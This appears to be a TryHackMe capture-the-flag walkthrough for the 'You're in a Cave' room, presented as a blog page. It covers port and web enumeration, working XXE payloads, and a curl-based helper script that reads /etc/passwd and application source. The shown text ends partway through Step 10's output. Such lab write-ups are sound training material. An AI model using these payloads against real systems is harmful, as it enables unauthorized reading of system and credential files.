@@ -1,0 +1,1277 @@
+<!doctype html><html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1"><meta name="description" content="My TryHackMe You are in a Cave walkthrough: web enumeration, XXE, foothold, and container escape."><title>You&#39;re in a Cave | Yoinked by Yoinkas</title><link rel="stylesheet" href="../assets/styles.css"><link rel="stylesheet" href="../assets/writeup-studio.css"><link rel="preconnect" href="https://fonts.googleapis.com"><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin><link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600;700;800&family=JetBrains+Mono:wght@400;700&display=swap" rel="stylesheet"></head><body class="ws-doc"><header class="site-header"><div class="container"><a class="logo" href="../index.html">Yoinked by Yoinkas</a><nav class="nav"><a href="../cybersecurity.html">CyberSecurity</a><a href="../hacking.html">Hacking</a><a href="index.html">Writeups</a></nav></div></header><main><section class="section"><article class="container post"><p class="meta">TryHackMe &middot; Insane &middot; Linux</p><h1>You&#39;re in a Cave</h1><p>I started by mapping every TCP service, then followed the web app and cave prompt until I found an XML external entity issue. That gave me local file reads and a route to a shell. From there I used the room clues to move through the game accounts, reach container root, and finish by escaping the container.</p>
+<h2>Step 1</h2><p>I began with a full TCP port scan and service detection. The all-ports sweep showed the web server, SSH, and the unusual service on 3333. I saved the output so I could refer back to versions and service clues.</p><pre><code>root in THM/MAChines/youre-in-a-cave 
+&#226;&#175; nmap -sC -sV -vv -T4 -p- 10.65.183.241 | tee nmap.scan 
+Starting Nmap 7.991 ( https://nmap.org ) at 2026-12-17 10:18 -0500
+NSE: Loaded 158 scripts for scanning.
+NSE: Script Pre-scanning.
+NSE: Starting runlevel 1 (of 3) scan.
+Initiating NSE at 10:18
+Completed NSE at 10:18, 0.00s elapsed
+NSE: Starting runlevel 2 (of 3) scan.
+Initiating NSE at 10:18
+Completed NSE at 10:18, 0.00s elapsed
+NSE: Starting runlevel 3 (of 3) scan.
+Initiating NSE at 10:18
+Completed NSE at 10:18, 0.00s elapsed
+Initiating Ping Scan at 10:18
+Scanning 10.65.183.241 [4 ports]
+Completed Ping Scan at 10:18, 0.05s elapsed (1 total hosts)
+Initiating Parallel DNS resolution of 1 host. at 10:18
+Completed Parallel DNS resolution of 1 host. at 10:18, 0.51s elapsed
+Initiating SYN Stealth Scan at 10:18
+Scanning 10.65.183.241 [65535 ports]
+Discovered open port 80/tcp on 10.65.183.241
+Discovered open port 2222/tcp on 10.65.183.241
+Discovered open port 3333/tcp on 10.65.183.241
+Completed SYN Stealth Scan at 10:19, 19.78s elapsed (65535 total ports)
+Initiating Service scan at 10:19
+Scanning 3 services on 10.65.183.241
+Completed Service scan at 10:20, 93.03s elapsed (3 services on 1 host)
+NSE: Script scanning 10.65.183.241.
+NSE: Starting runlevel 1 (of 3) scan.
+Initiating NSE at 10:20
+Completed NSE at 10:20, 1.20s elapsed
+NSE: Starting runlevel 2 (of 3) scan.
+Initiating NSE at 10:20
+Completed NSE at 10:20, 1.12s elapsed
+NSE: Starting runlevel 3 (of 3) scan.
+Initiating NSE at 10:20
+Completed NSE at 10:20, 0.00s elapsed
+Nmap scan report for 10.65.183.241
+Host is up, received echo-reply ttl 62 (0.026s latency).
+Scanned at 2026-12-17 10:18:42 EST for 115s
+Not shown: 65532 closed tcp ports (reset)
+PORT     STATE SERVICE    REASON         VERSION
+80/tcp   open  http       syn-ack ttl 62 Apache httpd 2.4.41 ((Ubuntu))
+|_http-title: Document
+|_http-server-header: Apache/2.4.41 (Ubuntu)
+| http-methods: 
+|_  Supported Methods: GET HEAD POST OPTIONS
+2222/tcp open  ssh        syn-ack ttl 62 OpenSSH 8.2p1 Ubuntu 4ubuntu0.1 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey: 
+|   3072 79:16:b1:ce:e1:16:79:b4:f1:c7:1f:09:05:b7:75:58 (RSA)
+| ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABgQDSaK6ObZFXig5BkU5l9Q93xGbK2DZHPk4lVbU3Bb0nTzNYK13RTmVxgsI99ib9UFNCNFE+z0/Whm1IEfd4zc163VpTBy8XWL+V/9SHALariFmB5oxY/9tYe2y22LLQQjvF5leuNglhawyDa9b/8v85EknYmtgSaw9adqdUFOkX/X9Od5xienC1SFclB+J3BShCTLdObEkhCPOj01EX31BdCfvbdBDpCtBLZy+eMUcnL9BKNHztDjoB6DDCiFvVwchi+B4a9UoXR+jqGyfKmawzVjySgC3EMJ8bhMvhq1Y1odXJ3UOc1UvEt0UbgGOUbsDXP2FeYKzhebLcMw3WPw7/0UH+P6bO3lpCDlT/8cFX3LQ/YPR+jWNXTaxJpSGgtdMQZtjZuxdhtqF4k7dcgnMqg6hlmoMm6L4ttK/BkW8WQPndulkhfijKxAbUjwBKJfzX84ECSakSk92slUH/ANyyceZG2x5GRF+/EMRasYF1+8nQ7UCw66LtkpYmhJGQOO8=
+|   256 35:60:6e:3b:a8:ac:4a:6a:76:42:3d:59:13:04:90:19 (ECDSA)
+| ecdsa-sha2-nistp256 AAAAE2VjZHNhLXNoYTItbmlzdHAyNTYAAAAIbmlzdHAyNTYAAABBBC5qUgJqhJDqY31rnfF1SEX79P2lCkxWrwIlMwyPbEBimlf8SryTdh0SeJbE1S+yopedohItJgZvnf7inSrqkk4=
+|   256 79:a6:05:ca:84:32:dc:59:b4:9b:8b:30:95:34:00:c8 (ED25519)
+|_ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIE4DPjU+eVlEZSI6qHQ8/JdPLYigyluwDMOC1+bLo5Op
+3333/tcp open  dec-notes? syn-ack ttl 62
+| fingerprint-strings: 
+|   DNSStatusRequestTCP, DNSVersionBindReqTCP, JavaRMI, NULL, RPCCheck, SMBProgNeg, X11Probe, kumo-server: 
+|     You find yourself in a cave, what do you do?
+|   FourOhFourRequest, GenericLines, GetRequest, HTTPOptions, Help, Kerberos, LPDString, RTSPRequest, SSLSessionReq, TLSSessionReq, TerminalServerCookie: 
+|     You find yourself in a cave, what do you do?
+|_    Nothing happens
+1 service unrecognized despite returning data. If you know the service/version, please submit the following fingerprint at https://nmap.org/cgi-bin/submit.cgi?new-service :
+SF-Port3333-TCP:V=7.991%I=7%D=12/17%Time=6B23FD6C%P=x86_64-pc-linux-gnu%r(
+SF:NULL,2D,&quot;You\x20find\x20yourself\x20in\x20a\x20cave,\x20what\x20do\x20y
+SF:ou\x20do\?\n&quot;)%r(GenericLines,3D,&quot;You\x20find\x20yourself\x20in\x20a\x2
+SF:0cave,\x20what\x20do\x20you\x20do\?\nNothing\x20happens\n&quot;)%r(LPDString
+SF:,3D,&quot;You\x20find\x20yourself\x20in\x20a\x20cave,\x20what\x20do\x20you\x
+SF:20do\?\nNothing\x20happens\n&quot;)%r(JavaRMI,2D,&quot;You\x20find\x20yourself\x2
+SF:0in\x20a\x20cave,\x20what\x20do\x20you\x20do\?\n&quot;)%r(kumo-server,2D,&quot;Yo
+SF:u\x20find\x20yourself\x20in\x20a\x20cave,\x20what\x20do\x20you\x20do\?\
+SF:n&quot;)%r(GetRequest,3D,&quot;You\x20find\x20yourself\x20in\x20a\x20cave,\x20wha
+SF:t\x20do\x20you\x20do\?\nNothing\x20happens\n&quot;)%r(HTTPOptions,3D,&quot;You\x2
+SF:0find\x20yourself\x20in\x20a\x20cave,\x20what\x20do\x20you\x20do\?\nNot
+SF:hing\x20happens\n&quot;)%r(RTSPRequest,3D,&quot;You\x20find\x20yourself\x20in\x20
+SF:a\x20cave,\x20what\x20do\x20you\x20do\?\nNothing\x20happens\n&quot;)%r(RPCCh
+SF:eck,2D,&quot;You\x20find\x20yourself\x20in\x20a\x20cave,\x20what\x20do\x20yo
+SF:u\x20do\?\n&quot;)%r(DNSVersionBindReqTCP,2D,&quot;You\x20find\x20yourself\x20in\
+SF:x20a\x20cave,\x20what\x20do\x20you\x20do\?\n&quot;)%r(DNSStatusRequestTCP,2D
+SF:,&quot;You\x20find\x20yourself\x20in\x20a\x20cave,\x20what\x20do\x20you\x20d
+SF:o\?\n&quot;)%r(Help,3D,&quot;You\x20find\x20yourself\x20in\x20a\x20cave,\x20what\
+SF:x20do\x20you\x20do\?\nNothing\x20happens\n&quot;)%r(SSLSessionReq,3D,&quot;You\x2
+SF:0find\x20yourself\x20in\x20a\x20cave,\x20what\x20do\x20you\x20do\?\nNot
+SF:hing\x20happens\n&quot;)%r(TerminalServerCookie,3D,&quot;You\x20find\x20yourself\
+SF:x20in\x20a\x20cave,\x20what\x20do\x20you\x20do\?\nNothing\x20happens\n&quot;
+SF:)%r(TLSSessionReq,3D,&quot;You\x20find\x20yourself\x20in\x20a\x20cave,\x20wh
+SF:at\x20do\x20you\x20do\?\nNothing\x20happens\n&quot;)%r(Kerberos,3D,&quot;You\x20f
+SF:ind\x20yourself\x20in\x20a\x20cave,\x20what\x20do\x20you\x20do\?\nNothi
+SF:ng\x20happens\n&quot;)%r(SMBProgNeg,2D,&quot;You\x20find\x20yourself\x20in\x20a\x
+SF:20cave,\x20what\x20do\x20you\x20do\?\n&quot;)%r(X11Probe,2D,&quot;You\x20find\x20
+SF:yourself\x20in\x20a\x20cave,\x20what\x20do\x20you\x20do\?\n&quot;)%r(FourOhF
+SF:ourRequest,3D,&quot;You\x20find\x20yourself\x20in\x20a\x20cave,\x20what\x20d
+SF:o\x20you\x20do\?\nNothing\x20happens\n&quot;);
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+NSE: Script Post-scanning.
+NSE: Starting runlevel 1 (of 3) scan.
+Initiating NSE at 10:20
+Completed NSE at 10:20, 0.00s elapsed
+NSE: Starting runlevel 2 (of 3) scan.
+Initiating NSE at 10:20
+Completed NSE at 10:20, 0.00s elapsed
+NSE: Starting runlevel 3 (of 3) scan.
+Initiating NSE at 10:20
+Completed NSE at 10:20, 0.00s elapsed
+Read data files from: /usr/share/nmap
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 121.89 seconds
+           Raw packets sent: 65551 (2.884MB) | Rcvd: 65536 (2.621MB)</code></pre>
+<h2>Step 2</h2><p>I connected to port 3333 with netcat and tried a few simple replies to the cave prompt. It kept saying nothing happened, so I treated this as a clue and enumerated the web app too.</p><pre><code>root in THM/MAChines/youre-in-a-cave took 2m2s 
+&#226;&#175; nc 10.65.183.241 3333                                 
+You find yourself in a cave, what do you do?
+run!
+Nothing happens
+                                                                                                                                                                                                                                            
+
+root in THM/MAChines/youre-in-a-cave took 7s 
+&#226;&#175; nc 10.65.183.241 3333
+You find yourself in a cave, what do you do?
+Nothing Happens 
+Nothing happens
+                                                                                                                                                                                                                                            
+
+root in THM/MAChines/youre-in-a-cave took 10s 
+&#226;&#175; nc 10.65.183.241 3333
+You find yourself in a cave, what do you do?
+Nothing happens
+Nothing happens</code></pre>
+<h2>Step 3</h2><p>I ran DIRB against yiac.thm with its common wordlist. It found the PHP landing page plus /matches and /search, mapping the small web app.</p><pre><code>root in THM/MAChines/youre-in-a-cave took 28s 
+&#226;&#175; dirb http://yiac.thm            
+
+-----------------
+DIRB v2.22    
+By The Dark Raver
+-----------------
+
+START_TIME: Thu Dec 17 10:59:39 2026
+URL_BASE: http://yiac.thm/
+WORDLIST_FILES: /usr/share/dirb/wordlists/common.txt
+
+-----------------
+
+GENERATED WORDS: 4612                                                          
+
+---- Scanning URL: http://yiac.thm/ ----
++ http://yiac.thm/index.php (CODE:200|SIZE:337)                                                                                                                                                                                            
++ http://yiac.thm/matches (CODE:200|SIZE:249)                                                                                                                                                                                              
++ http://yiac.thm/search (CODE:200|SIZE:197)                                                                                                                                                                                               
++ http://yiac.thm/server-status (CODE:403|SIZE:273)                                                                                                                                                                                        
+                                                                                                                                                                                                                                           
+-----------------
+END_TIME: Thu Dec 17 11:02:38 2026
+DOWNLOADED: 4612 - FOUND: 4</code></pre>
+<h2>Step 4</h2><p>I retried the cave service after the target address changed and tested another input. The response still gave me no direct path, so I kept following the web surface and room clues.</p><pre><code>root in THM/MAChines/youre-in-a-cave via &#226;˜• v25.0.5 took 38s 
+&#226;&#175; nc 10.67.187.47 3333   
+You find yourself in a cave, what do you do?
+run!
+Nothing happens
+                                                                                                                                                                                                                                            
+
+root in THM/MAChines/youre-in-a-cave via &#226;˜• v25.0.5 took 5s 
+&#226;&#175; nc 10.67.187.47 3333
+You find yourself in a cave, what do you do?
+search
+You can&#39;t see anything, the cave is very dark.
+
+                                                                                                                                                                                                                                            
+
+root in THM/MAChines/youre-in-a-cave via &#226;˜• v25.0.5 took 3s 
+&#226;&#175; nc 10.67.187.47 3333
+You find yourself in a cave, what do you do?
+matches
+You find a box of matches, it gives enough fire for you to see that you&#39;re in /home/cave/src.
+
+                                                                                                                                                                                                                                            
+
+root in THM/MAChines/youre-in-a-cave via &#226;˜• v25.0.5 took 2s 
+&#226;&#175; nc 10.67.187.47 3333
+You find yourself in a cave, what do you do?
+help 
+Nothing happens
+                                                                                                                                                                                                                                            
+
+root in THM/MAChines/youre-in-a-cave via &#226;˜• v25.0.5 took 2s 
+&#226;&#175; nc 10.67.187.47 3333
+You find yourself in a cave, what do you do?
+look
+Nothing happens</code></pre>
+<h2>Step 5</h2><p>I expanded content discovery with Feroxbuster and a larger directory list, checking PHP and TXT files to find routes the short list might have missed.</p><pre><code>root in /home/yoinkas via &#240;Ÿ v3.14.10 took 3s 
+&#226;&#175;       feroxbuster --url &quot;http://yiac.thm&quot; --wordlist /usr/share/wordlists/SecLists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-big.txt --threads 100 --extensions &quot;php,txt&quot; --random-agent 
+
+                                                                                                                                                                                                                                            
+ ___  ___  __   __     __      __         __   ___
+|__  |__  |__) |__) | /  `    /  \ \_/ | |  \ |__
+|    |___ |  \ |  \ | \__,    \__/ / \ | |__/ |___
+by Ben &quot;epi&quot; Risher &#240;Ÿ&#164;“                 ver: 2.14.0
+&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”&#172;&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€
+ &#240;ŸŽ&#175;  Target Url            &#226;”‚ http://yiac.thm/
+ &#240;Ÿš&#169;  In-Scope Url          &#226;”‚ yiac.thm
+ &#240;Ÿš€  Threads               &#226;”‚ 100
+ &#240;Ÿ“–  Wordlist              &#226;”‚ /usr/share/wordlists/SecLists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-big.txt
+ &#240;Ÿ‘Œ  Status Codes          &#226;”‚ All Status Codes!
+ &#240;Ÿ’&#165;  Timeout (secs)        &#226;”‚ 7
+ &#240;Ÿ&#166;&#161;  User-Agent            &#226;”‚ Random
+ &#240;Ÿ’‰  Config File           &#226;”‚ /etc/feroxbuster/ferox-config.toml
+ &#240;Ÿ”Ž  Extract Links         &#226;”‚ true
+ &#240;Ÿ’&#178;  Extensions            &#226;”‚ [php, txt]
+ &#240;Ÿ  HTTP methods          &#226;”‚ [GET]
+ &#240;Ÿ”ƒ  Recursion Depth       &#226;”‚ 4
+&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”&#180;&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€
+ &#240;Ÿ  Press [ENTER] to use the Scan Management Menu&#226;„&#162;
+&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€&#226;”€
+404      GET        9l       31w      270c Auto-filtering found 404-like response and created new filter; toggle off with --dont-filter
+403      GET        9l       28w      273c Auto-filtering found 404-like response and created new filter; toggle off with --dont-filter
+400      GET        0l        0w        0c http://yiac.thm/action.php
+200      GET       14l       27w      337c http://yiac.thm/
+200      GET        1l        1w      197c http://yiac.thm/search
+200      GET       14l       27w      337c http://yiac.thm/index.php
+200      GET        1l        1w      181c http://yiac.thm/attack
+200      GET        1l        1w      261c http://yiac.thm/lamp
+200      GET        1l        1w      249c http://yiac.thm/matches
+200      GET        1l        1w      161c http://yiac.thm/walk</code></pre>
+<h2>Step 6</h2><p>I tested the cave story commands directly. The replies to walk and lamp exposed another narrative hint, so I used that alongside the web enumeration.</p><pre><code>root in /home/yoinkas via &#240;Ÿ v3.14.10 
+&#226;&#175; nc 10.65.153.91 3333     
+You find yourself in a cave, what do you do?
+walk
+There&#39;s nowhere to go.
+
+                                                                                                                                                                                                                                            
+
+root in /home/yoinkas via &#240;Ÿ v3.14.10 took 2s 
+&#226;&#175; nc 10.65.153.91 3333 
+You find yourself in a cave, what do you do?
+lamp
+You grab a lamp, and it gives enough light to search around
+Action.class
+RPG.class
+RPG.java
+Serialize.class
+commons-io-2.7.jar
+run.sh
+
+                                                                                                                                                                                                                                            
+
+root in /home/yoinkas via &#240;Ÿ v3.14.10 took 4s 
+&#226;&#175; nc 10.65.153.91 3333 
+You find yourself in a cave, what do you do?
+attack
+You punch the wall, nothing happens.</code></pre>
+<h2>Step 7</h2><p>I sent a handcrafted XML request to /action.php with an external entity pointing at a local file. This tested whether the parser would resolve external entities and return the file contents.</p><pre><code>POST /action.php HTTP/1.1
+Host: yiac.thm
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Content-Type: Content-Type: application/xml
+Content-Length: 124
+Origin: http://yiac.thm
+Connection: keep-alive
+Referer: http://yiac.thm/
+Upgrade-Insecure-Requests: 1
+Priority: u=0, i
+
+&lt;?xml version=&quot;1.0&quot; encoding=&quot;UTF-8&quot;?&gt;
+&lt;!DOCTYPE foo [ &lt;!ENTITY xxe SYSTEM &quot;file:///etc/passwd&quot;&gt; ]&gt;
+&lt;action&gt;&amp;xxe;&lt;/action&gt;</code></pre>
+<h2>Step 8</h2><p>The server returned local account data in its response. That confirmed the XXE worked and gave me a file-read primitive as the web process.</p><pre><code>HTTP/1.1 200 OK
+Date: Sat, 19 Dec 2026 20:16:09 GMT
+Server: Apache/2.4.41 (Ubuntu)
+Vary: Accept-Encoding
+Content-Length: 1413
+Keep-Alive: timeout=5, max=100
+Connection: Keep-Alive
+Content-Type: text/html; charset=UTF-8
+
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+sys:x:3:3:sys:/dev:/usr/sbin/nologin
+sync:x:4:65534:sync:/bin:/bin/sync
+games:x:5:60:games:/usr/games:/usr/sbin/nologin
+man:x:6:12:man:/var/cache/man:/usr/sbin/nologin
+lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin
+mail:x:8:8:mail:/var/mail:/usr/sbin/nologin
+news:x:9:9:news:/var/spool/news:/usr/sbin/nologin
+uucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin
+proxy:x:13:13:proxy:/bin:/usr/sbin/nologin
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+backup:x:34:34:backup:/var/backups:/usr/sbin/nologin
+list:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin
+irc:x:39:39:ircd:/var/run/ircd:/usr/sbin/nologin
+gnats:x:41:41:Gnats Bug-Reporting System (admin):/var/lib/gnats:/usr/sbin/nologin
+nobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin
+_apt:x:100:65534::/nonexistent:/usr/sbin/nologin
+systemd-timesync:x:101:101:systemd Time Synchronization,,,:/run/systemd:/usr/sbin/nologin
+systemd-network:x:102:103:systemd Network Management,,,:/run/systemd:/usr/sbin/nologin
+systemd-resolve:x:103:104:systemd Resolver,,,:/run/systemd:/usr/sbin/nologin
+messagebus:x:104:105::/nonexistent:/usr/sbin/nologin
+sshd:x:105:65534::/run/sshd:/usr/sbin/nologin
+cave:x:1000:1000:,,,:/home/cave:/bin/bash
+door:x:1001:1001:,,,:/home/door:/bin/bash
+skeleton:x:1002:1002:,,,:/home/skeleton:/bin/bash</code></pre>
+<h2>Step 9</h2><p>I wrapped the request in a shell helper so I could repeat the XXE read cleanly, then added a base64 option for source files that might be altered in the response.</p><pre><code>root in /home/yoinkas via &#240;Ÿ v3.14.10 
+&#226;&#175; setopt nobanghist
+                                                                                                                                                                                                                                            
+
+root in /home/yoinkas via &#240;Ÿ v3.14.10 
+&#226;&#175; cat &gt; xxe.sh &lt;&lt;&#39;EOF&#39;
+#!/usr/bin/env bash
+
+HOST=&quot;http://yiac.thm/action.php&quot;
+
+read_xxe() {
+  local file=&quot;$1&quot;
+  local payload
+  payload=$(cat &lt;&lt;XML
+&lt;?xml version=&quot;1.0&quot; encoding=&quot;UTF-8&quot;?&gt;
+&lt;!DOCTYPE foo [ &lt;!ENTITY xxe SYSTEM &quot;file://${file}&quot;&gt; ]&gt;
+&lt;action&gt;&amp;xxe;&lt;/action&gt;
+XML
+)
+  curl -s -X POST &quot;$HOST&quot; \
+    -H &#39;Content-Type: application/xml&#39; \
+    --data-binary &quot;$payload&quot;
+}
+
+read_b64() {
+  local file=&quot;$1&quot;
+  local payload
+  payload=$(cat &lt;&lt;XML
+&lt;?xml version=&quot;1.0&quot; encoding=&quot;UTF-8&quot;?&gt;
+&lt;!DOCTYPE foo [ &lt;!ENTITY xxe SYSTEM &quot;php://filter/convert.base64-encode/resource=${file}&quot;&gt; ]&gt;
+&lt;action&gt;&amp;xxe;&lt;/action&gt;
+XML
+)
+  curl -s -X POST &quot;$HOST&quot; \
+    -H &#39;Content-Type: application/xml&#39; \
+    --data-binary &quot;$payload&quot; | base64 -d
+}
+EOF
+chmod +x xxe.sh
+source ./xxe.sh
+                                                                                                                                                                                                                                            
+
+root in /home/yoinkas via &#240;Ÿ v3.14.10 
+&#226;&#175; echo &quot;=== run.sh ===&quot;
+read_xxe /home/cave/src/run.sh
+
+echo &quot;=== RPG.java ===&quot;
+read_xxe /home/cave/src/RPG.java
+
+echo &quot;=== action.php (source) ===&quot;
+read_b64 /var/www/html/action.php
+
+echo &quot;=== index.php (source) ===&quot;
+read_b64 /var/www/html/index.php
+=== run.sh ===
+#!/bin/bash
+javac -cp &quot;.:commons-io-2.7.jar&quot; RPG.java
+java -cp &quot;.:commons-io-2.7.jar&quot; RPG
+=== RPG.java ===
+
+
+
+
+&lt;OUTPUT&gt;
+
+
+
+import java.util.*;
+import java.io.*;
+import java.io.IOException;
+import java.io.InputStream;
+import java.net.ServerSocket;
+import java.net.Socket;
+import java.net.URL;
+import java.net.URLConnection;
+import org.apache.commons.io.IOUtils;
+import java.util.Scanner;
+import java.util.logging.Level;
+import java.util.logging.Logger;
+
+public class RPG {
+
+    private static final int port = 3333;
+    private static Socket connectionSocket;
+
+    private static InputStream is;
+    private static OutputStream os;
+
+    private static Scanner scanner;
+    private static PrintWriter serverPrintOut;
+    public static void main(String[] args) {
+        try ( ServerSocket serverSocket = new ServerSocket(port)) {
+            while (true) {
+                connectionSocket = serverSocket.accept();
+
+                is = connectionSocket.getInputStream();
+                os = connectionSocket.getOutputStream();
+
+                scanner = new Scanner(is, &quot;UTF-8&quot;);
+                serverPrintOut = new PrintWriter(new OutputStreamWriter(os, &quot;UTF-8&quot;), true);
+                try {
+                    serverPrintOut.println(&quot;You find yourself in a cave, what do you do?&quot;);
+                    String s = scanner.nextLine();
+                    URL url = new URL(&quot;http://cave.thm/&quot; + s);
+                    URLConnection con = url.openConnection();
+                    InputStream in = con.getInputStream();
+                    String encoding = con.getContentEncoding();
+                    encoding = encoding == null ? &quot;UTF-8&quot; : encoding;
+                    String string = IOUtils.toString(in, encoding);
+                    string = string.replace(&quot;\n&quot;, &quot;&quot;).replace(&quot;\r&quot;, &quot;&quot;).replace(&quot; &quot;, &quot;&quot;);
+                    Action action = (Action) Serialize.fromString(string);
+                    action.action();
+                    serverPrintOut.println(action.output);
+                } catch (Exception ex) {
+                    serverPrintOut.println(&quot;Nothing happens&quot;);
+                }
+                connectionSocket.close();
+            }
+        } catch (IOException e) {
+            e.printStackTrace();
+        }
+    }
+}
+
+class Action implements Serializable {
+
+    public final String name;
+    public final String command;
+    public String output = &quot;&quot;;
+
+    public Action(String name, String command) {
+        this.name = name;
+        this.command = command;
+    }
+
+    public void action() throws IOException, ClassNotFoundException {
+        String s = null;
+        String[] cmd = {
+            &quot;/bin/sh&quot;,
+            &quot;-c&quot;,
+            &quot;echo \&quot;&quot; + this.command + &quot;\&quot;&quot;
+        };
+        Process p = Runtime.getRuntime().exec(cmd);
+        BufferedReader stdInput = new BufferedReader(new InputStreamReader(p.getInputStream()));
+        String result = &quot;&quot;;
+        while ((s = stdInput.readLine()) != null) {
+            result += s + &quot;\n&quot;;
+        }
+        this.output = result;
+    }
+}
+
+class Serialize {
+
+    /**
+     * Read the object from Base64 string.
+     */
+    public static Object fromString(String s) throws IOException,
+            ClassNotFoundException {
+        byte[] data = Base64.getDecoder().decode(s);
+        ObjectInputStream ois = new ObjectInputStream(
+                new ByteArrayInputStream(data));
+        Object o = ois.readObject();
+        ois.close();
+        return o;
+    }
+
+    /**
+     * Write the object to a Base64 string.
+     */
+    public static String toString(Serializable o) throws IOException {
+        ByteArrayOutputStream baos = new ByteArrayOutputStream();
+        ObjectOutputStream oos = new ObjectOutputStream(baos);
+        oos.writeObject(o);
+        oos.close();
+        return Base64.getEncoder().encodeToString(baos.toByteArray());
+    }
+}
+=== action.php (source) ===
+&lt;?php
+     
+    libxml_disable_entity_loader (false);
+    libxml_use_internal_errors(true);
+
+    $data = trim(file_get_contents(&#39;php://input&#39;));
+    if($data == &quot;&quot;){
+        $data = urldecode(trim(parse_url($_SERVER[&#39;REQUEST_URI&#39;], PHP_URL_QUERY)));
+    }
+    $dom = new DOMDocument();
+    $dom-&gt;loadXML($data, LIBXML_NOENT | LIBXML_DTDLOAD);
+    $xml = simplexml_import_dom($dom);
+     
+    if(!isset($xml)) {
+        header($_SERVER[&quot;SERVER_PROTOCOL&quot;].&quot; 400 Bad Request&quot;, true, 400);
+
+        if($_SERVER[&quot;CONTENT_TYPE&quot;] == &quot;application/xml&quot; || $_SERVER[&quot;CONTENT_TYPE&quot;] == &quot;text/xml&quot;){
+            foreach(libxml_get_errors() as $xmlError) {
+                echo $xmlError-&gt;message . &quot;\t&quot;;
+            }
+        }
+
+        exit;
+    }
+
+    echo $xml;
+?&gt;
+=== index.php (source) ===
+&lt;!DOCTYPE html&gt;
+&lt;html lang=&quot;en&quot;&gt;
+&lt;head&gt;
+    &lt;meta charset=&quot;UTF-8&quot;&gt;
+    &lt;meta name=&quot;viewport&quot; content=&quot;width=device-width, initial-scale=1.0&quot;&gt;
+    &lt;title&gt;Document&lt;/title&gt;
+&lt;/head&gt;
+&lt;body&gt;
+    &lt;form action=&quot;action.php&quot; method=&quot;post&quot;&gt;
+        &lt;span&gt;What do you do?&lt;/span&gt;
+        &lt;input type=&quot;text&quot; name=&quot;action&quot;&gt;
+    &lt;/form&gt;
+&lt;/body&gt;
+&lt;/html&gt;</code></pre>
+<h2>Step 10</h2><p>I used the helper to inspect the process identity, PHP handler, and game source and launcher. Reading the source helped me understand how the cave game handled actions and where its execution boundary was.</p><pre><code>root in /home/yoinkas via &#240;Ÿ v3.14.10 took 6s 
+&#226;&#175; # Confirm the UID/GID parsing the XML (likely www-data = 33)
+read_xxe /proc/self/status
+
+# Read the web app source (process can read its own files)
+read_xxe /var/www/html/action.php
+read_xxe /var/www/html/index.php
+
+# Read the cave source files revealed by `lamp`
+read_xxe /home/cave/src/run.sh
+read_xxe /home/cave/src/RPG.java
+
+# If file:// has issues on PHP source, use base64 filter
+read_b64 /var/www/html/action.php
+read_b64 /var/www/html/index.php
+read_b64 /home/cave/src/RPG.java
+
+
+
+Name:   apache2
+Umask:  0022
+State:  R (running)
+Tgid:   54
+Ngid:   0
+Pid:    54
+PPid:   48
+TracerPid:      0
+Uid:    33      33      33      33
+Gid:    33      33      33      33
+FDSize: 64
+Groups: 33 
+NStgid: 54
+NSpid:  54
+NSpgid: 48
+NSsid:  48
+VmPeak:   196080 kB
+VmSize:   196080 kB
+VmLck:         0 kB
+VmPin:         0 kB
+VmHWM:     14048 kB
+VmRSS:     14048 kB
+RssAnon:            4944 kB
+RssFile:            7192 kB
+RssShmem:           1912 kB
+VmData:     6164 kB
+VmStk:       132 kB
+VmExe:       524 kB
+VmLib:     14284 kB
+VmPTE:       136 kB
